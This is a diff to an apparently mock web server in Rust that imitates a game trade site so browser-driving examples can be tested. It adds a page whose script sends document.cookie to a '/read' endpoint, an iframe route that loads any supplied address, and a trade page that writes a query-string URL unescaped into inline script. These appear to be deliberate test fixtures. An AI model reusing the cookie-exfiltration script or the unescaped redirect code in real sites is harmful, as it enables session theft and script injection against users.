@@ -118,7 +118,11 @@ fn answer(w: &World, method: &str, path: &str, cookie: Option<&str>, body: &str)
         },
         "/login" => page(200, "", "<title>Log in</title><a href=/signed>Sign in</a><script>setTimeout(()=>location='/signed',300)</script>"),
         // Only the real window comes here (examples/window.rs).
-        "/signed" => page(200, "Set-Cookie: POESESSID=made-up-login; Path=/; HttpOnly", "<title>Signed in</title>Signed in"),
+        "/signed" => page(200, "Set-Cookie: POESESSID=made-up-login; Path=/; HttpOnly; Max-Age=86400", "<title>Signed in</title>Signed in"),
+        // The trade site's own pages, for the real browser (examples/tool.rs).
+        _ if route.starts_with("/trade/") || route.starts_with("/trade2/") => page(200, "", &trade_page(path, account.as_deref())),
+        "/elsewhere" => page(200, "", "<title>elsewhere</title><script>fetch('/read?'+encodeURIComponent(document.cookie))</script>Another site"),
+        "/frames" => page(200, "", &format!("<title>frames</title><iframe src='{}'></iframe>", path.split_once("?of=").map_or("", |p| p.1))),
         _ if route.contains("/search/") => json(200, r#"{"id":"Q","total":1,"result":["i0"]}"#.into()),
         _ if route.contains("/fetch/") => {
             // The pass only comes to those signed in.
@@ -133,6 +137,15 @@ fn answer(w: &World, method: &str, path: &str, cookie: Option<&str>, body: &str)
         _ if route.contains("/history/") => if account.is_some() { json(200, r#"{"result":[]}"#.into()) } else { json(401, r#"{"error":{"code":8,"message":"Unauthorized"}}"#.into()) },
         _ => json(404, r#"{"error":{"code":1,"message":"Resource not found"}}"#.into()),
     }
+}
+
+/// Says who is signed in, has two results, and does what its address says after
+/// `do=`: `to=` goes there, `pop=` opens a window on it.
+fn trade_page(path: &str, account: Option<&str>) -> String {
+    let who = account.map_or("visitor".into(), |a| format!("in as {a}"));
+    let does = if let Some((_, url)) = path.split_once("?to=") { format!("setTimeout(()=>location='{url}',500)") }
+        else if let Some((_, url)) = path.split_once("?pop=") { format!("window.open('{url}')") } else { String::new() };
+    format!("<title>{who}</title><body style='margin:0;background:#1e90b4'><div class=resultset><div class=row data-id=1>a</div><div class=row data-id=2>b</div></div><script>{does}</script>")
 }
 
 /// `WinHttp` in small: plain HTTP to the made-up site, whatever host is asked for.
